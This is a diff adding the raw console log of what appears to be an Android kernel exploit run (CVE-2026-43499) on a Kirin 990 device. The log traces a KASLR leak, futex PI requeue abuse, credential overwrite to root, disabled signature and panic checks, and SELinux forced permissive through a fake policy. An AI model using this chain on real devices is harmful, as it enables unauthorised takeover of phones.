@@ -1,0 +1,256 @@
+[32m[+] [0mpreload supervisor pid=5799 attempts=2
+[32m[+] [0mexploit attempt=1/2 pid=5800
+[32m[+] [0mstartup context pid=5800 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[32m[+] [0mstartup limits pid=5800 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[32m[+] [0mbuild config pid=5800 label=lio_kirin990_v5.10-43 slide=pselect main=exp64
+[32m[+] [0mp0 profile pid=5800 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff80034888d0 bootid_data=ffffff8003acbec0 init_task=ffffff80034947c0 root_tg=ffffff8003c86780 sysctl_bootid=ffffff8003e39d1c
+[32m[+] [0mashmem: path=/dev/ashmem3d25b587-2a69-4a63-9d74-233539f6dd1c (boot_id suffix)
+[32m[+] [0mslide-kaslr-ok source=forced pid=5800 base=ffffffd95d080000 slide=000000194d080000
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[31m[-] [0mprepare_kernel_page retry 1/72
+[31m[-] [0mKernelSnitch mm_struct leak failed
+[31m[-] [0mprepare_kernel_page retry 2/72
+[33m[*] [0mmm leaked=ffffff805fa04380 base=ffffff805fa00000 object_index=18
+[33m[*] [0mmm slabinfo before-leak-close mm_struct           2572   2686    960   34    8 : tunables    0    0    0 : slabdata    109    109      0
+[33m[*] [0mmm order3 absorb: pairs=1366 skbs=4098 free3 -1 -> -1 (target=0)
+[33m[*] [0mmm skb reclaim sends=24/24 (pairs=8 hold)
+[33m[*] [0mreplace_fake_fops this may cause deadlock
+[33m[*] [0mexp64 payload value=ffffff805fa00180 fake_lock=ffffff805fa004d0 write_target=ffffffd960b83108
+[33m[*] [0minstall_embedded_exp64: /data/local/tmp/cve-exp64-5800-1 (2237848 bytes)
+[33m[*] [0mCVE-2026-43499 WLZ-AN00 pid=24975
+[33m[*] [0mwaiter: FUTEX_WAIT_REQUEUE_PI on f_wait -> pi_target
+[33m[*] [0mmain: FUTEX_CMP_REQUEUE_PI on f_wait -> pi_target
+[33m[*] [0mstamp_fds: single pipe read-end on fds 64..255 (writer fd 600)
+[33m[*] [0mstamp: pselect6 nfds=320 waiter_off=0x30 prio=0
+[33m[*] [0mconsumer: waiter parked, firing trigger
+[33m[*] [0mconsumer: trigger ret=0 errno=0 (cfs-nice)
+[33m[*] [0mpi_cleanup: dangling pi_blocked_on nulled
+[33m[*] [0mmain: exploit chain complete (pi_clean_done=1).
+[33m[*] [0mmain: reported done fd=6 ret=1 errno=35
+[33m[*] [0mexp_stack_once: child pid=24975 reported done, left parked
+[33m[*] [0menter CFI stage
+[32m[+] [0mcfi: ashmem fd=4 path=/dev/ashmem3d25b587-2a69-4a63-9d74-233539f6dd1c errno=0
+[32m[+] [0mcfi: probe SET_NAME=0/0 GET_NAME=0/0 name='PROBE1'
+[33m[*] [0mcfi write ret=35 errno=0
+[33m[*] [0mcfi repair llseek ok=1 wr=8(0) rd=8(0) after=ffffffd95d4e6d38 want=ffffffd95d4e6d38
+[33m[*] [0mcfi read ret=35 errno=0
+[33m[*] [0mcfi step: restore misc_fops=ffffffd960b83108 <- ffffffd95ff52bd0
+[33m[*] [0mcfi step: restore done ret=8 errno=0
+[33m[*] [0mcfi step: slide boot_id restore
+[33m[*] [0mbootid: read ffffffd960b4bec0
+[33m[*] [0mbootid: read ret=8 before=ffffffd960eb9d1c errno=0
+[33m[*] [0mbootid: write ffffffd960b4bec0 <- ffffffd960eb9d1c
+[33m[*] [0mbootid: write ret=8 errno=0
+[33m[*] [0mslide restore boot_id data pid=5800 ret=8 before=ffffffd960eb9d1c want=ffffffd960eb9d1c after=ffffffd960eb9d1c errno=0
+[32m[+] [0m[ADB_VERIFY] init_task @ ffffffd9605147c0: comm="swapper/0" pid=0 tgid=0
+[32m[+] [0m[ADB_VERIFY] real_cred=ffffffd9605246a8 cred=ffffffd9605246a8 (expected init_cred=ffffffd9605246a8)
+[32m[+] [0m[ADB_VERIFY] tasks.next=ffffff803118a3b8 tasks.prev=ffffff8103c8e0b8 (self_init_task+0x538=ffffffd960514cf8)
+[32m[+] [0mgate: sig_enforce=0 (w=4) modules_disabled=0 (w=4) blacklist=0
+[32m[+] [0mdiag: panic_on_oops 1->0 (w=4) panic_on_warn 1->0 (w=4)
+[33m[*] [0mgate: hkip bitmap route skipped (HKIP_BITS unset)
+[33m[*] [0mrootsvc: stage enter
+[33m[*] [0mfk3: worker=25001 poff=ffffffaebe7f3000 real_jar=ffffff801f101e00 jr=8 fobj=ffffff805fa02200
+[33m[*] [0mfk3: fake jar swap=8 unshare=0 errno=0 uid=65534 (real_jar restored)
+[33m[*] [0mfk3: parent_fork=25001(0) ready=16 pid=25001 unshare=0(0)
+[33m[*] [0mgid0: stashed original security=ffffff809b5a7b80
+[33m[*] [0mfk3: fobj usage=2 uid=2000 uid2=2000
+[33m[*] [0mfk3: patch uid=4/4/4/4 userns=ffffffd9605232e8 want=ffffffd9605232e8 uidgid_back=000007d000000000
+[33m[*] [0mfk3: go uid=2000 gid=2000 (worker starts gid0 hand-off)
+[33m[*] [0mrootsvc: sidtab roots=ffffff800bde6000 ffffff8010a26000 0000000000000000 0000000000000000
+[33m[*] [0mrootsvc: sidtab discovered 58 leaf pages
+[33m[*] [0mrootsvc: sidtab leaf[0] @ ffffff800bde6000 off=0xde6000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[0] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[1] @ ffffff8010a21000 off=0xa21000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[1] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[2] @ ffffff8010a20000 off=0xa20000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[2] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[3] @ ffffff8010a23000 off=0xa23000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[3] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[4] @ ffffff8010a22000 off=0xa22000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[4] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[5] @ ffffff8010a25000 off=0xa25000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[5] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[6] @ ffffff8010a27000 off=0xa27000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[6] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[7] @ ffffff8010a24000 off=0xa24000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[7] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[8] @ ffffff801a71c000 off=0x71c000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[8] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[9] @ ffffff801a71e000 off=0x71e000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[9] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[10] @ ffffff801a719000 off=0x719000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[10] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[11] @ ffffff801a718000 off=0x718000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[11] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[12] @ ffffff801a71b000 off=0x71b000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[12] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[13] @ ffffff801a71a000 off=0x71a000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[13] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[14] @ ffffff80194ea000 off=0x4ea000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[14] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[15] @ ffffff80073c0000 off=0x3c0000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[15] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[16] @ ffffff80073c3000 off=0x3c3000 want=4096
+[33m[*] [0mfk3: worker enroll setresuid ret=0 errno=0 uid=0 gid=2000
+[33m[*] [0mrootsvc: sidtab leaf[16] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[17] @ ffffff800bde7000 off=0xde7000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[17] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[18] @ ffffff80194ed000 off=0x4ed000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[18] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[19] @ ffffff801a1f8000 off=0x1f8000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[19] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[20] @ ffffff802a003000 off=0x3000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[20] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[21] @ ffffff802a3fc000 off=0x3fc000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[21] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[22] @ ffffff80251a3000 off=0x1a3000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[22] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[23] @ ffffff80251a2000 off=0x1a2000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[23] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[24] @ ffffff8021459000 off=0x459000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[24] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[25] @ ffffff801d369000 off=0x369000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[25] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[26] @ ffffff800c25d000 off=0x25d000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[26] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[27] @ ffffff8021458000 off=0x458000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[27] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[28] @ ffffff801d219000 off=0x219000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[28] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[29] @ ffffff801d21b000 off=0x21b000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[29] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[30] @ ffffff8024bd4000 off=0xbd4000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[30] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[31] @ ffffff800f50c000 off=0x50c000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[31] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[32] @ ffffff800b374000 off=0x374000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[32] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[33] @ ffffff801dad9000 off=0xad9000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[33] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[34] @ ffffff801fc79000 off=0xc79000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[34] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[35] @ ffffff8093bff000 off=0xbff000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[35] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[36] @ ffffff800b1e8000 off=0x1e8000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[36] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[37] @ ffffff8083a60000 off=0xa60000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[37] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[38] @ ffffff8083a62000 off=0xa62000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[38] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[39] @ ffffff80bfd35000 off=0xd35000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[39] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[40] @ ffffff80bfd37000 off=0xd37000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[40] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[41] @ ffffff809bd51000 off=0xd51000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[41] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[42] @ ffffff800af91000 off=0xf91000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[42] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[43] @ ffffff8083a65000 off=0xa65000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[43] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[44] @ ffffff816fe84000 off=0xe84000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[44] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[45] @ ffffff816fe86000 off=0xe86000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[45] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[46] @ ffffff816fe81000 off=0xe81000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[46] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[47] @ ffffff816fe80000 off=0xe80000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[47] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[48] @ ffffff800b1eb000 off=0x1eb000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[48] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[49] @ ffffff81e169c000 off=0x69c000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[49] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[50] @ ffffff811ea06000 off=0xa06000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[50] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[51] @ ffffff8811a4b000 off=0xa4b000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[51] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[52] @ ffffff801a3cb000 off=0x3cb000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[52] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[53] @ ffffff8132380000 off=0x380000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[53] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[54] @ ffffff81aa8a7000 off=0x8a7000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[54] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[55] @ ffffff81b7455000 off=0x455000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[55] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[56] @ ffffff80c7b75000 off=0xb75000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[56] read=4096 errno=0
+[33m[*] [0mrootsvc: sidtab leaf[57] @ ffffff802577e000 off=0x77e000 want=4096
+[33m[*] [0mrootsvc: sidtab leaf[57] read=4096 errno=0
+[32m[+] [0mrootsvc: sidtab scan: shell=2247 shell_exec=1078 block=517 data_root=64 data=830 tmpfs=28 sys=62 vendor=70
+[33m[*] [0mrootsvc: svc_sid=73 (shell=2247 shell_exec=1078 init_type=698)
+[31m[-] [0mhvc3: .bss scratch disabled on LIO -> payload page route
+[33m[*] [0mrootsvc: relay_ready=0, installing sid=73
+[31m[-] [0mfk3: pstore dir open errno=13
+[33m[*] [0mfk3: worker go uid=0 gid=2000, forking relay
+[33m[*] [0mrootsvc: tsec blob lbs=0 osid/sid=73 exec_sid=0
+[33m[*] [0mrootsvc: tsec=ffffff805fa02400 immortal_usage=0x40000000 (write=4)
+[32m[+] [0mrootsvc: service sid=73 installed (uid=0, relay+worker)
+[33m[*] [0mrootsvc: worker setresgid ret=-1 errno=1 uid=0 gid=2000
+[33m[*] [0mrootsvc: worker stage=1 setresgid=-1 errno=0 uid=0 gid=2000
+[32m[+] [0mgid0: arm cpu=0 poff=ffffffaebe7f3000 fcache=ffffff805fa02000 fcpu=ffffff805fa02100 fobj=ffffff805fa02200
+[32m[+] [0mgid0: verify cache.cpu_slab=ffffffd1a120f100(w ffffffd1a120f100) obj_size=000000a8 cpu.freelist=ffffff805fa02200(w ffffff805fa02200) cpu.page=ffffff805fa02100(w ffffff805fa02100) enc=0022a05f80ffffff(w 0022a05f80ffffff)
+[33m[*] [0mrootsvc: arm=1 real_jar=ffffff801f101e00 orig_sec=ffffff809b5a7b80
+[32m[+] [0mrootsvc: fobj->security=tsec sid=73 (instant rj restore)
+[33m[*] [0mrootsvc: worker r1 commit ok uid=0 euid=0
+[32m[+] [0mrootsvc: live cred pinned tsec=ffffff805fa02400 usage=0x40000000
+[33m[*] [0mrootsvc: worker r2 commit ret=0 errno=0 uid=0
+[33m[*] [0mrootsvc: worker credentials committed sg=-1(1) gr=-1(1) recommit=1 uid=0 gid=2000
+[33m[*] [0mrootsvc: init-mode r2 real-cred commit rs=1 uid=0
+[33m[*] [0mrootsvc: final security=real-blob (blob kept=1, tsec=ffffff805fa02400)
+[33m[*] [0mrootsvc: relay child up uid=0 gid=2000
+[33m[*] [0mrelay: [A] relay child up uid=0 gid=2000 skip_cgroup=1 skip_hu=1
+[32m[+] [0mrootsvc: ready armed=1 setresgid=-1 setgroups=-1 recommit=1 uid=0 gid=2000 relay=1 (stage2 mode, avc path removed)
+[31m[-] [0mhvc3: .bss scratch disabled on LIO -> payload page route
+[33m[*] [0mhvc3: policydb hdr read ok=1 (policy=fffffffeafff0d80)
+[33m[*] [0mhvc3: nprim=3816 at pdb+0x70
+[33m[*] [0mhvc3: permissive node[0] start=0 all-bits
+[33m[*] [0mhvc3: permissive node[1] start=384 all-bits
+[33m[*] [0mhvc3: permissive node[2] start=768 all-bits
+[33m[*] [0mhvc3: permissive node[3] start=1152 all-bits
+[33m[*] [0mhvc3: permissive node[4] start=1536 all-bits
+[33m[*] [0mhvc3: permissive node[5] start=1920 all-bits
+[33m[*] [0mhvc3: permissive node[6] start=2304 all-bits
+[33m[*] [0mhvc3: permissive node[7] start=2688 all-bits
+[33m[*] [0mhvc3: permissive node[8] start=3072 all-bits
+[33m[*] [0mhvc3: permissive node[9] start=3456 all-bits
+[33m[*] [0mhvc3: node[0] write @ ffffff805fa02d08
+[33m[*] [0mhvc3: node[0]@ffffff805fa02d08 start=0 next=ffffff805fa02d48 m0=ffffffffffffffff rb=0000000000000000
+[33m[*] [0mhvc3: node[1] write @ ffffff805fa02d48
+[33m[*] [0mhvc3: node[1]@ffffff805fa02d48 start=384 next=ffffff805fa02d88 m0=ffffffffffffffff rb=0000000000000180
+[33m[*] [0mhvc3: node[2] write @ ffffff805fa02d88
+[33m[*] [0mhvc3: node[2]@ffffff805fa02d88 start=768 next=ffffff805fa02dc8 m0=ffffffffffffffff rb=0000000000000300
+[33m[*] [0mhvc3: node[3] write @ ffffff805fa02dc8
+[33m[*] [0mhvc3: node[3]@ffffff805fa02dc8 start=1152 next=ffffff805fa02e08 m0=ffffffffffffffff rb=0000000000000480
+[33m[*] [0mhvc3: node[4] write @ ffffff805fa02e08
+[33m[*] [0mhvc3: node[4]@ffffff805fa02e08 start=1536 next=ffffff805fa02e48 m0=ffffffffffffffff rb=0000000000000600
+[33m[*] [0mhvc3: node[5] write @ ffffff805fa02e48
+[33m[*] [0mhvc3: node[5]@ffffff805fa02e48 start=1920 next=ffffff805fa02e88 m0=ffffffffffffffff rb=0000000000000780
+[33m[*] [0mhvc3: node[6] write @ ffffff805fa02e88
+[33m[*] [0mhvc3: node[6]@ffffff805fa02e88 start=2304 next=ffffff805fa02ec8 m0=ffffffffffffffff rb=0000000000000900
+[33m[*] [0mhvc3: node[7] write @ ffffff805fa02ec8
+[33m[*] [0mhvc3: node[7]@ffffff805fa02ec8 start=2688 next=ffffff805fa02f08 m0=ffffffffffffffff rb=0000000000000a80
+[33m[*] [0mhvc3: node[8] write @ ffffff805fa02f08
+[33m[*] [0mhvc3: node[8]@ffffff805fa02f08 start=3072 next=ffffff805fa02f48 m0=ffffffffffffffff rb=0000000000000c00
+[33m[*] [0mhvc3: node[9] write @ ffffff805fa02f48
+[33m[*] [0mhvc3: node[9]@ffffff805fa02f48 start=3456 next=0000000000000000 m0=ffffffffffffffff rb=0000000000000d80
+[33m[*] [0mhvc3: [S1] write fake sidtab
+[33m[*] [0mhvc3: [S2] copy pdb part1 (0x3f8)
+[33m[*] [0mhvc3: [S3] copy pdb part2 (0x400)
+[33m[*] [0mhvc3: layout sidtab=ffffff800bc44000 fake=ffffff805fa02500 polidb=ffffff805fa02508 (aligned)
+[33m[*] [0mhvc3: avc pre-flush rc=0
+[33m[*] [0mhvc3: [S4] redirect state.policy
+[33m[*] [0mhvc3: fake=ffffff805fa02500 writes_ok=1 state.policy fffffffeafff0d80 -> ffffff805fa02500
+[32m[+] [0mhvc3: redirect live (nprim=3816 nodes=10 ALL permissive)
+[33m[*] [0mhvc3: [S5] custom_ctx enter
+[33m[*] [0mhvc3: ctx display disabled (SVC_CTX_NAME=off)
+[33m[*] [0mhvc3: [S6] custom_ctx done
+[32m[+] [0mrootsvc: hvc3 permissive live tsec=ffffff805fa02400 init=73
+[33m[*] [0mrootsvc: [P1] perm_ok set, before pstore dump
+[33m[*] [0mrootsvc: [P2] after pstore dump
+[33m[*] [0mrootsvc: [P3] before close(fd)
+[33m[*] [0mrootsvc: [P4] after close(fd)
+[32m[+] [0mpipe-physrw-summary pid=5800 done=1 root=1 kaslr=1 base=ffffffd95d080000 slide=000000194d080000
+[32m[+] [0mpipe physrw pid=5800 done=1 root=1 kaslr=1 uid=4294967295->4294967295
+[33m[*] [0mkeeper: skipped (NO_KEEPER)
+[32m[+] [0mstability keeper pid=-1 retaining reclaimed kernel pages
+[32m[+] [0mexploit completed attempt=1/2 elapsed_ms=35437
+[33m[*] [0mrootsvc: hu deploy ok=0 size=15856 cgroup_root=1
